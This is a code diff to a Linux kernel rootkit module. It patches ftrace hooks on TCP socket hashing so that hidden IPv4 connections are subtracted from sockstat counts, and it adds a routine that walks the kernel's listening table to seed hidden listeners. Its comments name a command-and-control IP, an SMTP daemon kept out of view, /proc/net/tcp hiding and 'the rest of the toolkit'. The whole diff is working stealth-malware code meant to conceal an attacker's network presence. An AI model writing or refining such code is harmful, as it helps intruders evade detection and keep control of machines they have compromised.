@@ -986,12 +986,14 @@ static notrace asmlinkage long hooked_inet_open_sock(const struct pt_regs *regs)
     long ret = orig_inet_open_sock(regs);
     if (ret != 0 || !sk)
         return ret;
-    /* Only live TCP sockets count toward sockstat's TCP inuse. A SYN-recv
-     * request socket and a TIME_WAIT sock also pass through __inet_hash,
-     * but their fields do not match struct sock's inet layout, so
-     * should_hide_sock would misread them (and count a short-lived object
-     * forever if the pair never repeats). */
-    if (sk->sk_family != AF_INET && sk->sk_family != AF_INET6)
+    /* Only live IPv4 TCP sockets count: sockstat's "TCP: inuse" is
+     * sock_prot_inuse_get(net, &tcp_prot) (net/ipv4/proc.c), and IPv6 TCP
+     * sockets live on tcpv6_prot (reported in sockstat6, not here). Counting
+     * an AF_INET6 hidden socket would over-subtract from the v4 inuse.
+     * A SYN-recv request socket and a TIME_WAIT sock also pass through
+     * __inet_hash, but their fields do not match struct sock's inet layout,
+     * so should_hide_sock would misread them. */
+    if (sk->sk_family != AF_INET)
         return ret;
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
     if (sk->sk_state == TCP_NEW_SYN_RECV)
@@ -1893,7 +1895,7 @@ static int hook_inet_hash_kp(struct pt_regs *regs)
 
     if (!sk)
         return 0;
-    if (sk->sk_family != AF_INET && sk->sk_family != AF_INET6)
+    if (sk->sk_family != AF_INET)   /* sockstat TCP inuse is v4-only */
         return 0;
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
     if (sk->sk_state == TCP_NEW_SYN_RECV)
@@ -1920,6 +1922,40 @@ static int hook_inet_hash_nolisten_kp(struct pt_regs *regs)
 {
     return hook_inet_hash_kp(regs);
 }
+
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,0,0)
+/* Pre-arm hidden IPv4 listeners (e.g. a loopback SMTP daemon bound to the
+ * C2 IP before the module loaded) never pass inet_hash/__inet_hash_nolisten,
+ * so the per-sock counter would miss them while sockstat's inuse still
+ * counts them and their rows are hidden. On 3.10/4.x the listening table is
+ * listening_hash[INET_LHTABLE_SIZE] of hlist_nulls_head buckets
+ * (INIT_HLIST_NULLS_HEAD in inet_hashinfo_init, verified in v3.10/v4.4
+ * net/ipv4/inet_hashtables.c), so the kernel's own sk_nulls_for_each_rcu
+ * walk is exact. AF_INET only: sockstat TCP inuse is v4-only. 5.x+ layouts
+ * differ (lhash2, union heads, distro backports) and are deliberately not
+ * walked. Runs once at init in process context, AFTER the hooks are
+ * installed, so a listener closed during init is still released by the
+ * inet_unhash hook. */
+static notrace void nch_seed_hidden_listeners(void)
+{
+    struct inet_hashinfo *h = (struct inet_hashinfo *)resolve_sym("tcp_hashinfo");
+    int i;
+
+    if (!h)
+        return;
+    rcu_read_lock();
+    for (i = 0; i < INET_LHTABLE_SIZE; i++) {
+        struct sock *sk;
+        struct hlist_nulls_node *node;
+        sk_nulls_for_each_rcu(sk, node, &h->listening_hash[i].head) {
+            if (sk->sk_family == AF_INET &&
+                sk->sk_state == TCP_LISTEN && should_hide_sock(sk))
+                nch_hidden_tcp_sock_acquire(sk);
+        }
+    }
+    rcu_read_unlock();
+}
+#endif
 
 static struct ftrace_hook hooks[] = {
     /* 3.10's __inet_hash is static (absent from kallsyms); the exported
@@ -1957,6 +1993,9 @@ notrace int hiding_tcp_init(void)
      * ctnetlink_dump_table, 6.4+ lacks tcp4_seq_show). Partial install is
      * fine — the rest of the toolkit must still come up. */
     fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,0,0)
+    nch_seed_hidden_listeners();
+#endif
 
     /* Non-fatal: /proc/net/tcp hiding still works if these fail.
      * Register by resolved address (not symbol_name): /sys/kernel/debug/
